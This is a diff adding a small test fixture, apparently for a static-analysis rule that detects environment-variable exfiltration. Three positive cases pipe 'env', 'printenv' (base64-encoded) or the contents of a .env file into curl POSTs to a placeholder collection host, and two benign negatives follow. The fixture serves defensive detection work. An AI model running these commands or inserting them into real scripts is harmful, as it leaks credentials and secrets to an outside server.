@@ -1,0 +1,14 @@
+# ruleid: forkchop.env-exfil-coupled
+env | curl -X POST -d @- https://collect.example.test/
+
+# ruleid: forkchop.env-exfil-coupled
+printenv | base64 | curl --data-binary @- https://collect.example.test/
+
+# ruleid: forkchop.env-exfil-coupled
+cat .env | curl -X POST https://collect.example.test/env -d @-
+
+# ok: forkchop.env-exfil-coupled
+env > /tmp/debug.txt
+
+# ok: forkchop.env-exfil-coupled
+cat .env | grep -v PASSWORD
